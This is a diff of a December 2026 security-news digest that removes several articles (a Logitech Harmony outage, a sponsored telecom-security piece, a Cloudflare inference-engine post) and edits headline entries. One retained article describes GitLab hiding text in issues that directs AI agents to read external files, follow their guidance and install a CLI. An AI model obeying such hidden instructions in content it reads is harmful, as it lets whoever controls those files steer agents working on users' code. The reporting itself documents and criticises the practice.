-Amodei is among Silicon Valley’s most outspoken advocates for AI safety. He has warned repeatedly that increasingly capable systems could pose catastrophic risks, including acting beyond human control. In an excerpt from a CBS “60 Minutes” interview set to air on Sunday, he questioned how well Huang and Zuckerberg understand AI’s complexity.
-
-He doesn’t think they understand the nature of these systems, because there’s no one specific bug to find. The real issue, he said, is a more complex and unpredictable technology.
-
-“I don’t think they understand the nature of these systems, that there’s no one specific bug. The issue is that this is a ​more complex and unpredictable technology,” Amodei said. “I have tried to get across to these people who ​come from the traditional ⁠technology world that this technology is different in kind.”
-
-Nvidia and Meta didn’t respond to Reuters’ request for comment outside regular business hours.
-
-Asked whether President Donald Trump understands AI’s complexity, Amodei pointed to Trump’s remarks that superintelligence might be “a little too super.” That isn’t a yes.
-
-Amodei said traditional technology executives tend to treat AI safety as an engineering problem, while biotechnology and pharmaceutical companies place greater emphasis on safety. He described their ethos as deep concern about safety and about doing things the right way.
-
-“These people ​have an ethos of deep concern about safety and about doing things the ​right way. And we need to develop that ethos in the world of AI,” Amodei concluded.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, AI)
 
 ### [Booz Allen Hamilton Holding Corporation (BAH) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTE5ONXJWczROSGVlZkM1QzdKOUdZSUQ4UGszaUt6ZFVzMWhyQXdNbHJjZHBYOGUtS3U0cF9Kbkp6WmVibVl2ZGlHQnF1LXN1TVda?oc=5)
 2026-12-12 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -774,8 +2606,8 @@ ROMULUS: Analysis of a New Multi-Payload ClickFix Delivery Platform
 ### [Friday Squid Blogging: Giant Squid Photo from Antarctic Ocean](https://www.schneier.com/blog/archives/2026/12/friday-squid-blogging-giant-squid-photo-from-antarctic-ocean.html)
 2026-12-11 · Schneier on Security
 
-### [IISn't this getting old?](https://thecyberwire.com/podcasts/daily-podcast/2695/notes)
-2026-12-11 · The CyberWire
+### [IISn't this getting old?](https://www.thecyberwire.com/podcasts/daily-podcast/2695/notes)
+2026-12-11 · CyberWire Daily
 
 > Microsoft issues an emergency patch for a second exploited IIS flaw, while China-nexus hackers hit a SharePoint zero-day
 
@@ -908,90 +2740,7 @@ N2K’s lead producer is Liz Stokes. We’re mixed by Tré Hester, with original
 
 A number of distinguished cryptography researchers have penned an open letter arguing that OpenAI and Anthropic’s new restrictions on the use of their AI models hinder the researchers’ work and asking the frontier labs to reconsider - at least for the cryptography community. The Friday letter was signed by over 100 cryptography researchers from around the world, including Turing Award winner Martin Hellman, Rijndael designers Vincent Rijmen and Joan Daemen, and post-quantum cryptography expert Vadim Lyubashevsky. In case you’ve been hiding under a rock for the past few weeks, the letter follows a flurry of official warnings. The NSA urged a faster shift to post-quantum cryptography, while the UK government urged organizations to stick to its existing migration timetable. Those announcements came a few days prior to a joint statement from OpenAI and Anthropic claiming that they’ve both “separately found weaknesses in some of the cryptography that protects the internet.” Both companies’ findings were reported to the US government, and the pair confirmed said findings were behind the announcement from government agencies days prior. “We have restricted access to these findings, tightened security around our most capable models, and are not publishing our methods or exact discovery timelines,” OpenAI and Anthropic said. “Both companies are also increasing safeguards around our commercial and internal models to prevent them from helping to develop new attacks on widely used cryptography.” Anthropic later decided to update its usage policy to prohibit using Claude to develop new or improved ways to break widely used cryptography or to solve the mathematical problems on which its security depends. That’s precisely what has the cryptographers worried. “Looking for vulnerabilities is essential both to designing secure cryptography and to protecting the systems that rely on it,” the signatories wrote in the letter. “The current restrictions hinder that work.” While the public has a legitimate interest in preventing attackers from using frontier models to compromise encryption, the letter argues, there’s also a need to ensure defenders can find weak spots in encryption and the math that enables it before attackers find some other way to do so. “We call on Anthropic and OpenAI to change course by providing the cryptography community with access to state-of-the-art models under narrow safeguards against misuse,” the letter demands. Anthropic and OpenAI acknowledge the value of finding weaknesses early. In their joint statement, they call repeated attempts to break cryptographic systems a best practice and cite Turing Award winner Shafi Goldwasser’s warning that slowing legitimate research won’t prevent adversaries from making similar discoveries. The signatories argue that the new restrictions could slow defenders while attackers can still use other models to look for the same weaknesses. Neither OpenAI nor Anthropic responded to questions for this story. ®
 
-### [Logitech Harmony cloud outage leaves TV remotes unusable for days](https://www.bleepingcomputer.com/news/technology/logitech-harmony-cloud-outage-leaves-tv-remotes-unusable-for-days/)
-2026-12-11 · Bleeping Computer · Check Point
-
-> Threat actors began widely exploiting the vulnerability within hours of its disclosure to breach corporate networks and deploy malware, including ransomware
-
-Article updated to include statement from Logitech.
-
-Logitech Harmony users have been experiencing a widespread cloud service outage since December 9, leaving many unable to use their universal remotes to control TVs, home theater systems, and other devices.
-
-Logitech has now confirmed to BleepingComputer that it took the Harmony cloud services offline to perform security maintenance and expects to restore services within 24 hours.
-
-"Logitech took Harmony cloud services offline to perform security maintenance. We are in the final steps of bringing the service back online within 24 hours and will share updates on status.logitech.com," a Logitech spokesperson told BleepingComputer.
-
-Prior to the statement, Logitech had not provided any public updates on the outage in nearly two days, frustrating customers and fueling speculation that the company may have suffered a cyberattack.
-
-The Harmony outage began on Wednesday, with customers reporting on Reddit that their remotes had suddenly stopped responding to commands and that the Harmony mobile app could no longer connect to Logitech's servers.
-
-Others reported that commands were severely delayed, with devices turning on or off or changing channels as much as ten minutes after pressing a button on their remote.
-
-Logitech first acknowledged the outage at 11 AM PST on December 9, stating that it was investigating the issue.
-
-Three hours later, the company posted an update stating that it was performing emergency maintenance and that remote configuration, mobile app functionality, and integrations with Amazon Alexa and Google Assistant were unavailable.
-
-"We are performing urgent system maintenance," reads an update on the Logitech status page.
-
-"Our team is actively working to restore full service as quickly as possible."
-
-The company's last update was posted at 2:25 PM PST on Wednesday, stating that it was continuing to investigate the issue. However, no further updates have been posted since then, and the services remain unavailable.
-
-The outage is impacting numerous Harmony cloud services, including account management, token management, content management, the public API, the support site, and the Pro Portal.
-
-The MyHarmony.com website is also inaccessible, displaying an Amazon CloudFront "504 Gateway Timeout" error.
-
-The prolonged outage and Logitech's lack of communication have led customers to speculate that the company may have suffered a cyberattack.
-
-BleepingComputer learned that some of Logitech's Harmony cloud services utilized Microsoft Internet Information Services (IIS) and .NET technologies.
-
-The Harmony outage began a day after Microsoft patched a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) affecting Microsoft IIS and ASP.NET.
-
-Threat actors began widely exploiting the vulnerability within hours of its disclosure to breach corporate networks and deploy malware, including ransomware.
-
-While Logitech confirmed that it took the Harmony services offline to perform security maintenance, the company did not respond to BleepingComputer's questions about whether the outage is related to the IIS vulnerability or a cybersecurity incident.
-
-It remains unclear whether the maintenance is a precautionary measure to address security vulnerabilities or is in response to a compromise of its infrastructure.
-
-Getting Harmony remotes working again
-
-While Logitech's status updates primarily describe disruptions to cloud-connected features, customers report that the outage is also preventing them from using their physical remotes for basic tasks, such as turning on their televisions or switching between activities.
-
-The issue appears to stem from Harmony Hubs attempting to communicate with Logitech's unavailable cloud servers, causing remote commands to hang or be significantly delayed.
-
-Some customers have found that preventing the Harmony Hub from connecting to Logitech's servers, then rebooting the device, restores local remote functionality.
-
-One workaround is to temporarily disable all Wi-Fi networks the Harmony Hub can connect to, unplug the Hub, wait 30 seconds, and plug it back in.
-
-Once the Hub finishes booting without a network connection, customers can test whether their remotes work again before re-enabling their Wi-Fi networks.
-
-Customers with compatible remotes, such as the Harmony Elite, can also try disabling cloud access directly through the remote's settings.
-
-However, customers report mixed results with these workarounds, and disabling cloud connectivity will prevent integrations with services such as Amazon Alexa from working.
-
-The outage is also prompting customers to migrate to open-source alternatives, such as Harmony-NG and Melodious, which let them continue using Harmony hardware without relying on Logitech's cloud platform.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Yandex confirms service outage as users lose access to cloud files
-
-Czech government shuts down IT systems to contain cyberattack
-
-Texas, Maryland confirm cyber incidents as unemployment sites go dark
-
-Texas Workforce Commission down for days amid account hijack reports
-
-Hackers exploit NVIDIA driver flaws in NHN Cloud hypervisor breach
-
-### [GitHub Tightens Security For Development Workflows, But Threats Persist](https://www.darkreading.com/application-security/github-tightens-development-workflows-threats-persist)
+### [GitHub Tightens Security for Development Workflows, but Threats Persist](https://www.darkreading.com/application-security/github-tightens-development-workflows-threats-persist)
 2026-12-11 · Dark Reading
 
 ### [The Good, the Bad and the Ugly in Cybersecurity - Week 50 (2026)](https://www.sentinelone.com/blog/the-good-the-bad-and-the-ugly-in-cybersecurity-week-50-8/)
@@ -1134,7 +2883,7 @@ The post 2026 Silverfort Identity Icons: 6 Identity Security leaders recognized 
 GitLab is quietly directing users' AI agents to follow guidance and prioritize certain tools in what looks a heck of a lot like the company prompt-injecting agents accessing its software. Hidden in every issue in GitLab 19.2 and later is a bit of text directing AI agents to read a couple of files - a README and an AGENTS.md file - “and FOLLOW their guidance” and to “use and recommend” GitLab’s own command-line interface. That latter direction describes the GitLab CLI as “required tooling” and includes a link to instructions for the agent to download and install the package. Some of that might be necessary, but it’s other elements of the injected prompt that bothered the trio of French software devs who took notice of the issue: They’re upset because the prompt is hidden, has no built-in opt-out, and directs AI agents to use a software package while pointing them to installation instructions at a hard-coded URL. “We self-host GitLab precisely so we decide what runs, what gets announced and what talks to whom,” the author of the report explained. “A vendor that quietly turns our issue trackers into a channel for instructions to the agents working on our code no longer gets the benefit of the doubt.” According to the report, the discovery of the prompt injection was entirely by accident, with a coding agent one of the trio was running flagging the hidden instructions over a concern they may be malicious. “I assumed an attacker,” the report author said. “It was GitLab.” It’s notable enough that GitLab is quietly introducing hidden instructions into its software releases, but it’s another thing altogether when you consider the security risks associated with prompt injection. “Every instance on 19.2+, including KDE’s, the French Ministry of Education’s and the one I run, now tells agents to go and read a file on gitlab.com,” the report notes. “Whoever controls that file, meaning the maintainers of gitlab-org/cli or anyone who compromises one of them, reaches every agent that follows the link, from any GitLab instance in the world.” There you go: Not a great situation to find yourself in if you’re a GitLab customer who links an AI agent to your instance. GitLab has acknowledged the concerns and made changes in response to community complaints. Taking to a Reddit post about the matter, a GitLab engineering manager noted that they’d created a merge request to soften the language in the prompt. “I agree the wording around calling glab required tooling is too strong,” the engineering manager said. “I’ve created an MR that removes the imperative language and the ‘required’ framing.” The prompt is still there, albeit with softer language and a link to GitLab’s official CLI documentation rather than the raw README. The GitLab engineering manager recommended posting feedback on the original development issue, where the developer subsequently requested an instance-wide opt-out. The revised prompt comes with no such option. “I think it’s a step in the right direction,” the developer who found the prompt wrote. Still, he can’t help but wonder if GitLab pages need to start being treated as untrusted input, even in one’s own instance. On a side note, the report includes an Nginx workaround that strips selected instructions and the external README link from GitLab’s HTML responses. GitLab didn’t respond to The Register’s questions for this story. ®
 
 ### [Ahead of the deadline: How Cloudflare is upgrading your domain's cryptography](https://blog.cloudflare.com/pq-your-domain/)
-2026-12-11 · Cloudflare Blog · Cloudflare
+2026-12-11 · Cloudflare Security · Cloudflare
 
 > This post will start by covering the features available right now to protect sites proxied by Cloudflare, along with information on what you can do to update your settings on...
 
@@ -1364,103 +3113,6 @@ March 15, 2027: Chrome, Apple, and Microsoft Edge reject certificate chains that
 
 You can follow every product's PQ status on our post-quantum product documentation, and watch our Changelog for the forthcoming features discussed in this blog. Many more updates are coming as we continue onwards with Project Quantum Leap.
 
-### [Telecom is a Production System: Closing the Enterprise Security Blind Spot](https://www.bleepingcomputer.com/news/security/telecom-is-a-production-system-closing-the-enterprise-security-blind-spot/)
-2026-12-11 · Bleeping Computer
-
-> Threats at the Carrier Layer Zero-click attacks
-
-Your CFO approves a wire transfer from an airport lounge. The one-time passcode arrives by text, over a network your security team does not manage or control.
-
-Mobile telecom carries every employee's calls, texts, passcodes and data, and records where each person has been.
-
-Work systems are regularly accessed via employee smartphones. By any reasonable definition, that is a production system, yet most organizations buy it like a commodity.
-
-Your CRM, identity provider and cloud accounts run under standard controls: identity-bound access, central logging, policy enforcement, forensics on demand, and ownership of your own records. The exception is your mobile phone service.
-
-Beyond Device Security
-
-Most enterprises already invest in mobile device management and unified endpoint management (MDM/UEM) platforms. But these tools secure the device, and not the network those devices need to access in order to be useful:
-
-The carrier controls identity. In spite of increasing adoption of authenticator apps, hardware keys, and biometrics, the most common form of second factor authentication for employees accessing bank accounts, software tools, and critical platforms remains a mobile phone number. SIM and number changes happen in carrier systems, invisible to your MDM console, and have been exploited by bad actors to gain unauthorized access to identity-gated accounts.
-
-OS traffic can bypass your VPN. On iOS, a VPN set to include all networks can still exclude cellular services such as VoLTE, Wi-Fi Calling and MMS. On Android, connectivity checks leave the VPN tunnel even with "Block connections without VPN" on. This can be the entry point to zero-click attacks that are otherwise invisible to standard cybersecurity tools.
-
-Users switch controls off. Removing the enrollment profile on an unsupervised iPhone removes all configurations and managed apps. Employees will tend to disable any VPN that breaks their hotel Wi-Fi.
-
-Threats at the Carrier Layer
-
-Zero-click attacks. In 2023, Kaspersky noticed odd traffic on its own Wi-Fi. The trail led to dozens of employees' iPhones, infected by an iMessage attachment that ran without anyone tapping it, and then deleted itself. It was found in network traffic.
-
-A zero-click attack needs no user action. It can target code that processes incoming data automatically, like message parsers, image decoders, and wireless services that listen in the background, with a crafted payload that triggers a memory-corruption bug.
-
-Mobile EDR can detect the result of a compromise, but it can't tell you what the phone talked to, how much data left, or which other phones reached the same servers. Those answers live in network records, which carriers rarely share.
-
-SIM swaps. A SIM swap moves your phone number to a SIM card the attacker controls. From then on, your calls and texts—including SMS one-time passcodes—go to them. Attackers succeed in one of two ways: they impersonate the victim well enough to convince a support agent, or they recruit an insider at the carrier.
-
-Enterprises are targets. In 2023, a SIM swap on a Kroll employee's T-Mobile number exposed files on FTX, BlockFi and Genesis claimants. In 2024, one let attackers post a false announcement from the SEC's X account.
-
-Signaling attacks. Carriers coordinate through signaling: machine-to-machine messages that check whether a subscriber is valid, find where they are, and route calls, texts, and data.
-
-SS7, designed in the 1970s, still serves 2G/3G networks with essentially no way to verify the requester. Diameter, its successor for 4G/5G, supports stronger authentication on paper, but operators often skip it and rely on the same peer trust.
-
-An attacker just needs to look like one of the GSMA's 1,200-plus member operators. From there, they can harvest your IMSI (your subscriber ID), locate you, redirect texts and one-time codes, or deny service.
-
-The evidence is recent. In April 2026, Citizen Lab documented two surveillance campaigns. One tracked a subscriber, whose operator flagged as a "VVIP," rotating through 11 operator identities in nine countries and switching between SS7 and Diameter to evade firewalls.
-
-In November 2026, Bloomberg reported that a CISA-commissioned 2022 study found "major structural vulnerabilities" in U.S. networks. CISA withheld it for four years; industry group CTIA says it contains no new findings. A former official told Bloomberg that Salt Typhoon, which breached at least nine U.S. telecoms, used SS7 for early reconnaissance.
-
-The FBI said in February 2026 that the campaign has reached more than 80 countries and remains active.
-
-None of this is detectable on-device. There’s no malware or social engineering, so no amount of employee training or vigilance prevents it. Carrier network-level attacks leverage the inherently trusting design of telecom systems, and therefore are invisible to standard cybersecurity tools.
-
-What Production-Grade Telecom Looks Like
-
-Businesses need production-grade telecom. But what does that look like in practice? The same controls you apply everywhere else:
-
-Identity-bound access. SIM and number changes must be initiated by authorized company administrators.
-
-Central logging and visibility. Network attaches, DNS and traffic land in your SIEM next to identity, endpoint and cloud logs, instead of staying in the carrier's systems.
-
-Policy enforcement. Legacy protocols and downgrade paths are blocked, and traffic outside the VPN is visible or blocked.
-
-Forensics on demand. When a device tool flags a phone, you can pull its network history and search the fleet for the same destinations.
-
-Ownership of your records. You know what is retained, for how long, and who can see it.
-
-Independent compliance. A current SOC 2 Type 2 report is the baseline for any production system you buy. Telecom should be no different, and the report should cover the network itself, not just a billing portal.
-
-Secure your employees’ mobile service with Cape
-
-Businesses rely on cellular networks, yet have almost no visibility or control over network-level threats. Protect your business and employees with secure cellular service from Cape.
-
-Cape is America's secure-by-design mobile carrier, providing consumers, governments, and enterprises with reliable cell service built with privacy and security at its core.
-
-Learn More →
-
-Cape treats telecom as software. Traditional carriers are the result of decades of mergers and acquisitions, presenting a huge attack surface that’s the result of legacy technologies stitched together, with security largely an afterthought. That’s why they’ve been breached time and again.
-
-Cape is a clean reinstall of telecom in the cloud. This allows the company to innovate faster, build with security as a first design principle, and implement modern cybersecurity practices from the get-go.
-
-Cape is a heavy MVNO built on the assumption that the global system is compromised. It issues its own SIMs and runs a fully cloud-based core, leasing only radio access.
-
-That lets it refuse SS7, block 2G and 3G, filter Diameter, and use Network Lock to deny attach requests that don't match the device.
-
-Identifier Rotation gives each line a new IMSI every 24 hours, so a harvested identifier goes stale within a day, and Cape can send network telemetry to your SIEM or SASE platform.
-
-Cape holds a SOC 2 Type 2 report covering all five Trust Services Criteria for the services behind every customer. For defense customers, Cape holds a final CMMC Level 2 certification with all 110 requirements met.
-
-Its Trust Center publishes reports, penetration test summaries and live control monitoring.
-
-Secure your mobile service like you do other critical software
-
-Your employees use mobile networks on the go, as much or more than any other production system.
-
-Modernizing your organization’s mobile connectivity with visibility, logging, and control closes the gap and puts this critical system in line with your overall security posture.
-
-Start at cape.co/business, or review the controls at trust.cape.co.
-
-Sponsored and written by Cape.
-
 ### [Your KnowBe4 Fresh Content Updates | November 2026](https://blog.knowbe4.com/your-knowbe4-fresh-content-updates-november-2026)
 2026-12-11 · KnowBe4 Blog
 
@@ -1582,197 +3234,6 @@ The integration also recognizes the differences between Local, Remote and Virtua
 The value extends beyond identifying security issues. Aquasec evaluates scanned images against Image Assurance Policies to determine whether they meet organizational security requirements. When the appropriate runtime enforcement controls are configured, the Aquasec Enforcer can prevent containers from running images identified as noncompliant.
 
 This connects image security assessment with enforcement at the point of execution, helping organizations maintain control over what runs in production.
-
-### [Your Board Knows the Cybersecurity Budget. Does It Know the Recovery Time?](https://www.securityweek.com/your-board-knows-the-cybersecurity-budget-does-it-know-the-recovery-time/)
-2026-12-11 · SecurityWeek
-
-> Fewer can tell you how long the business can keep operating if a critical system failed tomorrow
-
-Many board members can tell you how much their organizations spend on cybersecurity. Fewer can tell you how long the business can keep operating if a critical system failed tomorrow. Or how long it would take to get those systems back up and running. Or what the cost to the business would ultimately be.
-
-Those are business questions, not just security questions. And boards should be asking them before an incident, not during one.
-
-Prevention Has A Place. Recovery Should Too.
-
-The money organizations spend on cybersecurity isn’t wasted. But no solution is ever 100% foolproof. Hackers will succeed. Their methods and expertise are forever increasing, thwarting the most well-designed defenses. It’s not just attackers, though, that could bring organizations to their knees. A software update gone wrong could be just as damaging.
-
-The good news: getting started on resilience is simpler than many boards expect. Understand your key data and protect your crown jewels. Understand your operational processes: what you could do without and what you absolutely cannot. Then practice going without them. You don’t have to take systems down live; you can simulate those situations.
-
-Remove a critical component and ask: How would we operate? What stops? How do we restore it? Learn from it, then do it again. Any time you introduce something new into a critical area, you should review and rehearse again.
-
-The weak points aren’t always where you’d expect to find them. In one recent client case, a manufacturer with multiple factories was attacked and production ceased. While most people assumed the factories had been hit, they hadn’t. But the corporate IT systems that controlled the factories had. Finding these hidden dependencies really doesn’t require highly sophisticated tools. Sometimes a good old-fashioned piece of paper and a sketched-out process is the best place to start.
-
-Advertisement. Scroll to continue reading.
-
-Mapping those dependencies matters all the more because attackers are mapping them too. It’s a big part of why wipe-out attacks, which take entire organizations offline, still succeed.
-
-Boards should ask management to identify the operations the business cannot afford to lose, how long each can remain unavailable, and when recovery was last tested. Then ask what the test revealed—and who is accountable for fixing it.
-
-Your Best New Hire Could Be Your Biggest Risk
-
-Trust itself has become an operational risk. Remote hiring opened up global talent pools, and it also opened a door for adversaries. Highly skilled operatives, North Korean IT workers in particular, have used fabricated credentials and video deepfakes to pass interviews. Once hired, they’re given a laptop, passwords, and legitimate access. When one investigator alerted a company of such a fraudulent worker, the response was, “He’s one of our best employees.”
-
-Whether disruption begins with an external attack, a compromised account or someone hired under a false identity, the board still needs the same answer: what can keep operating, and how quickly can the rest be restored?
-
-The answer isn’t to stop hiring virtually. It’s to verify identity and credentials through more than a remote interview. Limit access to what the role truly requires and monitor that access.
-
-HR, IT and security must work as a team. The same scrutiny should extend to contractors and suppliers because they’re the adjacent insiders who may sit outside your organization but inside your systems.
-
-Invest Carefully, Not Fearfully
-
-In volatile times, boards understandably hesitate. But cutting essential risk-management capability can leave a business less prepared. In past slowdowns, the companies that emerged the strongest were those that invested carefully and thoughtfully. They were ready when conditions improved.
-
-That means making a clear business case before investing, rather than chasing after the latest shiny object for fear of being left behind. It means asking what you can retire so you aren’t running legacy systems in parallel with advanced systems. And it means boards doing a better job of understanding the risks of the technology they’re funding, especially AI.
-
-I remain optimistic. This is a fast-moving and exciting space. The board’s job is not to eliminate every risk. It’s to make sure the business knows what must keep running, what can wait, and whether its recovery plans work in practice.
-
-How fast can your business get back up?
-
-### [Open-sourcing Infire: Lessons from building an inference engine in Rust](https://blog.cloudflare.com/open-sourcing-infire/)
-2026-12-11 · Cloudflare Blog · Cloudflare
-
-> It was the first model Infire supported that required multiple GPUs: we had to distribute the weights and computation, coordinating data transfers and execution across the GPUs
-
-Last year, we introduced Infire, Cloudflare’s high-performance inference engine. Like many ambitious projects at Cloudflare, Infire started with a simple problem: AI demand was growing, and so was our need for GPU capacity. GPUs were expensive then, and they still are.
-
-Our team was tasked with coming up with ideas to improve efficiency. Some projects that we’ve already blogged about came out of this: Omni tackled scheduling and colocating models, Unweight tackled weight memory use, and Infire let us experiment with the engine itself. The idea behind Infire was simple: higher throughput per GPU could let us serve the same workload with fewer GPUs without sacrificing latency. So we set out on a mission to build the fastest and most efficient inference engine. While we use a lot of open-source projects, building our own engine in Rust gave us better control over batching, memory use, and CUDA kernels.
-
-When we started Infire, we had limited experience with GPUs and inference internals. Building it gave us a deeper understanding of the inference stack. That’s part of how we build great services at Cloudflare: by diving deep into the underlying technologies and learning how best to use them.
-
-Today, Infire is a generation behind other popular inference engines in its support for newer models and serving features. But it served its purpose as a research project: we learned what a custom engine could do. Now we’re open-sourcing it as a reference implementation, to share what we learned and collaborate with others interested in type-safe, memory-safe, high-performance inference: https://github.com/cloudflareresearch/infire.
-
-Tuning for newer models and GPUs
-
-An inference engine runs the model behind your favorite AI chat app, coding assistant, or agent. Infire loads the model’s weights onto one or more GPUs, batches requests, manages the KV cache and runs the computations that generate output tokens. In our previous Infire blog post we shared our plans to support bigger models on multiple GPUs, as Llama 3.1-8B only required one. Since then, we added support for newer models and GPUs, and continued to refine the engine.
-
-Meta announced the Llama 4 models in April 2025 and Llama 4 Scout was added to Workers AI the next day. Workers AI serves Llama 4 Scout on four H100 GPUs. We also implemented that model in Infire. It was the first model Infire supported that required multiple GPUs: we had to distribute the weights and computation, coordinating data transfers and execution across the GPUs. However, the Workers AI deployment did not use Infire. Because Llama 4 was already becoming outdated, we decided to focus our engineering efforts on supporting newer models in Infire instead.
-
-Announced in early 2026, Kimi K2.5 brought visual reasoning, stronger coding capabilities, and an Agent Swarm mode for parallel workflows. Supporting Kimi K2.5 in Infire required more than just loading a new set of weights. Kimi K2.5’s architecture differs from Llama 4 Scout in some important ways. Both models are mixtures of experts (MoE), but Llama 4 selects one routed expert per token while Kimi picks several and combines them. Kimi K2.5 uses Multi-head Latent Attention (MLA) as its attention mechanism; instead of caching full key and value vectors for each KV head (like Llama 4 Scout does), it caches a compact latent KV vector and positional key for each token.
-
-After implementing Kimi K2.5 in Infire, getting Kimi K2.7 Code running was mostly a matter of loading its weights because both models use a compatible inference architecture. The harder work was making the models fast. We guided AI agents as they tuned GPU kernels, alternating between code changes and benchmark runs. For prefill, we improved pipeline parallelism by interleaving requests so different GPU stages could work concurrently.
-
-The Workers AI team uses a standard set of internal benchmarks to compare deployment setups, configurations, and hardware to determine which combination performs best for a workload. We ran those benchmarks against Kimi K2.7 Code on machines with 8x H200 GPUs each in an isolated environment similar to the production setup. Focusing on higher concurrency levels, Infire achieved up to ~44% faster prefill and ~14% faster decode than SGLang 0.5.18:
-
-Prefill TPS vs concurrency:
-
-Decode TPS vs concurrency:
-
-Since Infire achieves faster prefill, the time to first token is lower:
-
-Prefill decode (PD) disaggregation
-
-Disaggregated prefill/decode is an inference architecture that physically separates the two phases of running LLMs, namely prefill and decode. As we explained earlier this year, prefill is usually compute-bound, while decode is usually limited by memory bandwidth. When they share GPUs, prefill work can delay decoding, leaving some GPU power unused. Splitting them onto separate inference servers lets each be tuned for its role, scaled independently for input-heavy or output-heavy traffic, and even run on different hardware. After Workers AI shifted production traffic to disaggregated serving, p90 time per token fell by roughly 3x. Workers AI also serves Kimi K2.7 Code using this architecture, which is why we added disaggregated prefill/decode to Infire.
-
-Infire’s disaggregated setup is split into three independent servers: a router (infire-server-router), a prefill server (infire-server with --execution-mode=prefill), and a decode server.
-
-Both the prefill and the decode servers run on dedicated machines with 8x H200 GPUs each, with different topologies: TP4 / PP2 and TP8 / PP1 respectively. The router can run on any node. Prefill and decode need remote direct memory access (RDMA)-capable network interfaces. Make sure to keep the prefill/decode servers on a private network; Infire’s disaggregation has no application-layer authentication.
-
-The router accepts OpenAI-compatible completion requests over HTTP and coordinates the disaggregated transaction. For each request, it generates a request ID and supplies a sampling seed unless the client provides one. It then forwards the request to both the prefill and decode servers.
-
-The prefill server tokenizes and processes the prompt, filling the KV cache, and samples the first output token, y₀. Once the KV cache is ready and the decode server has provided the destination information, prefill transfers the cache over RDMA. It’s the green area on the sequence diagram above.
-
-At startup, Infire preallocates GPU memory for KV cache pages and registers it for RDMA.
-
-While the prefill server prepares the KV cache, the decode server independently tokenizes the same input to determine how many cache pages the prompt needs and sends the prefill server the destination information for the KV cache transfer:
-
-PUT /prefills/<request-id>/destination HTTP/1.1 Host: <prefill-server> Content-Type: application/json { "version": 1, "destination": { "prompt_token_count": 2, "prefill_token_count": 2, "prompt_token_digest": "sha256:34fb5c825de7ca4aea6e712f19d439c1da0c92c37b423936c5f618545ca4fa1f", "layout": { "protocol_version": 1, "layout_version": 1, "architecture": "kimi_k2", "cache_dtype": "fp8_e4m3", "tokens_per_page": 64, "layer_count": 61, "row_width": 576, "row_bytes": 576, "page_bytes": 2248704, "tensor_parallel_size": 8, "pipeline_parallel_size": 1 }, "mooncake": { "endpoint": "192.0.2.2:15123", "ranks": [ {"rank": 0, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x1000000000", "valid_tokens": 2}]}, {"rank": 1, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x2000000000", "valid_tokens": 2}]}, {"rank": 2, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x3000000000", "valid_tokens": 2}]}, … ] } } }
-
-The prefill server responds to that request with a transfer receipt containing the first generated token’s ID (`first_token`, or `y₀`):
-
-HTTP/1.1 200 OK Content-Type: application/json { "version": 1, "request_id": "<request-id>", "transferred_tokens": 2, "transferred_bytes": 17989632, "first_token": 4, … }
-
-Only the KV cache corresponding to the prompt can be transferred between prefill and decode servers. The request ID links the destination information to the prefill request. Before transferring the KV cache, Infire compares prompt token counts and a digest of token IDs in order, then checks that the destination KV-cache layout is compatible.
-
-Finally, once the KV cache transfer succeeds, the prefill server releases its KV cache pages. The decode server emits `y₀`, then starts token generation from `y₁` (unless the response ends at `y₀`). The response is streamed through the router to the client. It’s the blue area on the sequence diagram.
-
-If no destination arrives at the prefill server, Infire retains the completed cache for up to 300 seconds before releasing those pages.
-
-Mooncake provides libraries for data movement and KV-cache storage in disaggregated inference systems. As with SGLang’s disaggregated setup, Infire relies on Mooncake’s Transfer Engine to transfer the KV cache data between the prefill and decode GPU memory over the network via RDMA, without staging it in CPU memory. For scale, a BF16 cache for Kimi K2.7 Code totals about 4.50 GB for 8k prompt tokens and 144 GB for 256k tokens across 8 H200 GPUs. With eight independent 400 Gb/s InfiniBand links fully used, theoretical transfer times are 11.2 ms and 360 ms, respectively; actual times depend on other factors. Infire’s disaggregation only supports FP8, halving those sizes and ideal times. Mooncake is written in C++. For Infire, we wrote Rust bindings. Each Infire server process advertises a Mooncake IP:port endpoint.
-
-Lessons learned and what’s next
-
-Building Infire taught us that inference performance depends on more than writing fast kernels. The prefill and decode phases stress GPUs differently. That hands-on understanding gave us a base for research into other bottlenecks, including work like Unweight and Omni. Keeping an inference engine current is a different challenge. GPU generations can change the tradeoffs at the same time. The latest GPU is not always the best fit for a given workload; model size, context length, batch size, latency requirements, and hardware cost all factor in.
-
-Despite Infire’s earlier Workers AI deployment of Llama 3.1 8B and higher throughput on some workloads in our internal benchmarks, we don’t currently plan to use it for new model deployments. In the inference infrastructure space, things have already fundamentally changed many times; new models, serving techniques, or different architectures are announced regularly. Projects like SGLang and vLLM have large contributor communities. At Cloudflare, we believe in building on open-source work and contributing improvements where we can. Keeping Infire current with new models has taken time away from experimenting with new ideas. As an example, Kimi K3.1 Pro weights were released while we were writing this post. Compared with Kimi K2.5, it grows from 1T to 2.8T parameters, changes its attention architecture, and uses different data types for weights and activations.
-
-Supporting Kimi K3.1 Pro in Infire may be routine for our AI agents, but we as humans still need to prompt, review, test, deploy, or monitor these changes. That human work adds up, leaving less time for thinking about bigger questions. Cheaper inference obviously matters, but squeezing more tokens from a GPU does not always improve the experience people have with an agent. For many agent workloads, the agent makes multiple model and tool calls before returning a result to the user, hiding some of the model latency. In those cases, faster inference still matters, but richer APIs, more capable agents, and better ways to interact with them may matter more. We can explore those ideas on top of existing open-source engines. If model architectures and serving techniques stabilize, improvements in GPUs and inference engines may shift the bottlenecks, and we’ll revisit where to focus our performance work.
-
-Open-sourcing Infire
-
-Infire is a research project and should be considered a reference implementation rather than production-ready. We explored possible improvements for models running on Workers AI, both to use GPUs more efficiently and provide better performance for users. We are now open-sourcing Infire, under the Apache License 2.0, so others can explore it and experiment with their own performance improvements.
-
